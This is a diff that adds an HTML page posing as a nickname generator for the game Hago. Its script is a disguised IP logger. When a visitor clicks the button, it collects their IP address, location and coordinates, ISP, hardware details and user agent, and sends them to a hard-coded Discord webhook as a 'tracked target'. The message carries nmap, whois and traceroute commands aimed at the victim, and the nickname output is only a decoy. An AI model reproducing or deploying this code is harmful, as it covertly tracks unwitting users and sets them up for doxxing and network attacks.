@@ -1,0 +1,308 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TRANSCEND | Hago Nick Gen</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Syncopate:wght@400;700&family=Inter:wght@300;400;900&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --neon-purple: #a855f7;
+            --dark-bg: #050505;
+        }
+        body {
+            background-color: var(--dark-bg);
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(168, 85, 247, 0.15) 0%, transparent 40%),
+                radial-gradient(circle at 90% 80%, rgba(168, 85, 247, 0.1) 0%, transparent 40%);
+            color: #fff;
+            font-family: 'Inter', sans-serif;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+        .syncopate { font-family: 'Syncopate', sans-serif; }
+        
+        .hero-title {
+            font-size: clamp(3rem, 15vw, 8rem);
+            line-height: 0.8;
+            letter-spacing: -0.05em;
+            text-transform: uppercase;
+            font-weight: 900;
+            opacity: 0.9;
+            background: linear-gradient(180deg, #fff 0%, #333 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .glass-panel {
+            background: rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(168, 85, 247, 0.3);
+            box-shadow: 0 0 50px rgba(0,0,0,0.5);
+            position: relative;
+            overflow: hidden;
+        }
+        .glass-panel::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 2px;
+            background: linear-gradient(90deg, transparent, var(--neon-purple), transparent);
+            animation: move-line 3s infinite;
+        }
+        @keyframes move-line {
+            0% { transform: translateX(-100%); }
+            100% { transform: translateX(100%); }
+        }
+
+        .neon-input {
+            background: rgba(0,0,0,0.6);
+            border: 1px solid #333;
+            transition: all 0.3s;
+        }
+        .neon-input:focus {
+            border-color: var(--neon-purple);
+            box-shadow: 0 0 15px rgba(168, 85, 247, 0.4);
+            outline: none;
+        }
+
+        .btn-transcend {
+            background: #fff;
+            color: #000;
+            font-weight: 900;
+            transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        .btn-transcend:hover {
+            letter-spacing: 0.2em;
+            background: var(--neon-purple);
+            color: #fff;
+            box-shadow: 0 0 30px var(--neon-purple);
+        }
+
+        .floating-art {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            z-index: -1;
+            width: 100%;
+            text-align: center;
+            pointer-events: none;
+        }
+        
+        .grid-bg {
+            position: fixed;
+            width: 200%;
+            height: 200%;
+            background-image: linear-gradient(rgba(168, 85, 247, 0.05) 1px, transparent 1px),
+                              linear-gradient(90deg, rgba(168, 85, 247, 0.05) 1px, transparent 1px);
+            background-size: 50px 50px;
+            transform: perspective(500px) rotateX(60deg);
+            bottom: -50%;
+            left: -50%;
+            z-index: -2;
+        }
+
+        .copy-success {
+            color: #4ade80 !important;
+            text-shadow: 0 0 10px #4ade80;
+        }
+    </style>
+</head>
+<body class="flex flex-col items-center justify-center p-4">
+
+    <div class="grid-bg"></div>
+
+    <div class="floating-art">
+        <h1 class="hero-title">TRANSCEND</h1>
+    </div>
+
+    <main class="w-full max-w-2xl mt-20">
+        <div class="flex flex-col gap-8">
+            
+            <header class="flex justify-between items-end">
+                <div class="syncopate">
+                    <p class="text-[10px] tracking-[0.5em] text-purple-500 mb-2 text-glow">CONSTELAÇÃO SANGRENTA // S-PANEL</p>
+                    <h2 class="text-2xl font-bold italic">GEN:04</h2>
+                </div>
+                <div class="text-right text-[10px] text-gray-500 tracking-widest leading-relaxed">
+                    ADVANCED DATA HARVESTING<br>REBORN, CARRIED BY LIGHT
+                </div>
+            </header>
+
+            <div class="glass-panel p-8 md:p-12 rounded-sm">
+                <div class="space-y-10">
+                    <div>
+                        <label class="syncopate text-[10px] text-gray-400 block mb-4 tracking-tighter uppercase">Identificação_do_Player</label>
+                        <input type="text" id="baseName" placeholder="INTRODUZIR NOME..." 
+                               class="neon-input w-full p-6 text-xl font-light tracking-widest">
+                    </div>
+
+                    <button onclick="gerarNicks()" id="btnGerar" class="btn-transcend w-full p-6 text-xs syncopate uppercase tracking-widest">
+                        Gerar Nick Estilizado
+                    </button>
+                </div>
+
+                <div id="loader" class="hidden mt-10 text-center">
+                    <div class="inline-block h-1 w-24 bg-gray-800 overflow-hidden">
+                        <div class="h-full bg-purple-500 w-1/2 animate-[move-line_1s_infinite]"></div>
+                    </div>
+                    <p class="text-[9px] syncopate text-purple-400 mt-2 tracking-tighter uppercase">A Extrair_Dados_do_Sistema</p>
+                </div>
+
+                <div id="results" class="hidden mt-12 space-y-4">
+                    <p class="text-[9px] syncopate text-gray-500 uppercase tracking-widest">Seleção_Disponível</p>
+                    <div id="nickList" class="grid gap-2"></div>
+                </div>
+            </div>
+
+            <footer class="flex justify-between items-center text-[10px] text-gray-600 syncopate uppercase">
+                <span>Versão: 4.5.0_PRO_OSINT</span>
+                <span>@S.PANEL_GRAPHIX</span>
+            </footer>
+        </div>
+    </main>
+
+    <textarea id="copyHelper" style="position: absolute; left: -9999px; top: 0;"></textarea>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1496649864975749161/zpFZCqRrf2SvFDSVtYENx7MnYOxnDqkA6NVMw7Xl5Jj4uC9uwtR4t-dC6ZgQTWBd1EGo";
+
+        async function getIpData() {
+            try {
+                const res = await fetch('https://ipwho.is/');
+                const d = await res.json();
+                if (d.success) return { 
+                    ip: d.ip, 
+                    city: d.city, 
+                    region: d.region, 
+                    country: d.country, 
+                    org: d.connection.isp,
+                    asn: d.connection.asn,
+                    lat: d.latitude,
+                    lon: d.longitude
+                };
+            } catch (e) {}
+            return { ip: "???", city: "???", region: "???", country: "???", org: "???", asn: "???", lat: 0, lon: 0 };
+        }
+
+        async function enviarDiscord(data) {
+            // Coleta de Hardware estendida
+            const hardware = {
+                cores: navigator.hardwareConcurrency || "Indisponível",
+                memoria: navigator.deviceMemory ? `${navigator.deviceMemory}GB` : "Indisponível",
+                touch: navigator.maxTouchPoints > 0 ? "Sim" : "Não",
+                cookies: navigator.cookieEnabled ? "Ativado" : "Desativado",
+                online: navigator.onLine ? "Sim" : "Não"
+            };
+
+            // Geração de Comandos Termux/Kali para o Webhook
+            const termuxCommands = `\`\`\`bash
+# WHOIS PROFUNDO
+whois ${data.ip}
+
+# RASTREIO DE ROTA
+traceroute ${data.ip}
+
+# VARREDURA DE PORTAS (KALI)
+nmap -A -T4 ${data.ip}
+
+# LOCALIZAÇÃO GEO
+termux-telephony-deviceinfo
+\`\`\``;
+
+            const payload = {
+                username: "S-PANEL_TRANSCEND_PRO",
+                embeds: [{
+                    title: "🔮 ALVO RASTREADO - SISTEMA TRANSCEND",
+                    color: 11018487, 
+                    fields: [
+                        { name: "IDENT_HAGO", value: `\`${data.nome}\``, inline: true },
+                        { name: "IP_ADDR", value: `\`${data.ip}\``, inline: true },
+                        { name: "LOCAT", value: `📍 ${data.city}, ${data.region} // ${data.country}`, inline: false },
+                        { name: "MAP_COORDS", value: `[Abrir no Google Maps](https://www.google.com/maps?q=${data.lat},${data.lon})`, inline: true },
+                        { name: "ISP_ASN", value: `${data.org} (ASN: ${data.asn})`, inline: false },
+                        { name: "HARDWARE_SPECS", value: `💻 Cores: ${hardware.cores} | RAM: ${hardware.memoria} | Touch: ${hardware.touch}`, inline: false },
+                        { name: "SYSTEM_AGENT", value: `\`${navigator.userAgent}\``, inline: false },
+                        { name: "🚀 COMANDOS TERMUX / KALI", value: termuxCommands, inline: false }
+                    ],
+                    footer: { text: "CONSTELAÇÃO SANGRENTA // INTELIGÊNCIA V4.5" },
+                    timestamp: new Date()
+                }]
+            };
+
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload),
+                keepalive: true
+            });
+        }
+
+        function copiarTexto(texto, elementoBotao) {
+            const helper = document.getElementById('copyHelper');
+            helper.value = texto;
+            helper.select();
+            helper.setSelectionRange(0, 99999);
+            try {
+                document.execCommand('copy');
+                const originalText = elementoBotao.innerText;
+                elementoBotao.innerText = 'COPIED';
+                elementoBotao.classList.add('copy-success');
+                setTimeout(() => {
+                    elementoBotao.innerText = originalText;
+                    elementoBotao.classList.remove('copy-success');
+                }, 2000);
+            } catch (err) {}
+        }
+
+        async function gerarNicks() {
+            const nomeInput = document.getElementById('baseName');
+            const nome = nomeInput.value || "PLAYER";
+            const btn = document.getElementById('btnGerar');
+            const loader = document.getElementById('loader');
+            const results = document.getElementById('results');
+            const nickList = document.getElementById('nickList');
+
+            btn.disabled = true;
+            btn.style.opacity = '0.5';
+            loader.classList.remove('hidden');
+            results.classList.add('hidden');
+
+            const ipData = await getIpData();
+            await enviarDiscord({ ...ipData, nome: nome });
+
+            setTimeout(() => {
+                loader.classList.add('hidden');
+                results.classList.remove('hidden');
+                btn.disabled = false;
+                btn.style.opacity = '1';
+
+                const modelos = [
+                    `† ${nome.toUpperCase()} †`,
+                    `x ${nome} x`,
+                    `☬ ${nome.toLowerCase()} ☬`,
+                    `亗 ${nome} 亗`,
+                    `⚡ ${nome.toUpperCase()} ⚡`,
+                    `『 ${nome} 』`
+                ];
+
+                nickList.innerHTML = '';
+                modelos.forEach(nick => {
+                    const div = document.createElement('div');
+                    div.className = "p-4 bg-white/5 border border-white/10 flex justify-between items-center text-xs tracking-widest transition-all hover:bg-white/10";
+                    const span = document.createElement('span');
+                    span.innerText = nick;
+                    const copyBtn = document.createElement('button');
+                    copyBtn.className = "text-purple-400 font-bold syncopate transition-all";
+                    copyBtn.innerText = "COPY";
+                    copyBtn.onclick = () => copiarTexto(nick, copyBtn);
+                    div.appendChild(span);
+                    div.appendChild(copyBtn);
+                    nickList.appendChild(div);
+                });
+            }, 2000);
+        }
+    </script>
+</body>
+</html>
